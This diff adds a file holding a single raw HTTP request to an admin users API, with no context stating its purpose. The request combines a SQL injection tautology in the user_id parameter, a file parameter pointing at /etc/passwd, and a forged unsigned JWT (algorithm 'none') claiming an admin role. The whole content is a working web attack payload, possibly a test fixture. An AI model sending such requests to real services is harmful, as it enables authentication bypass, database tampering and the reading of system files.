@@ -1,0 +1,5 @@
+GET /api/v1/admin/users?user_id=1' OR '1'='1&debug=true&file=/etc/passwd HTTP/1.1
+Host: api.example.com
+Authorization: Bearer eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJ1c2VyX2lkIjoxLCJyb2xlIjoiYWRtaW4ifQ.
+Content-Type: application/json
+
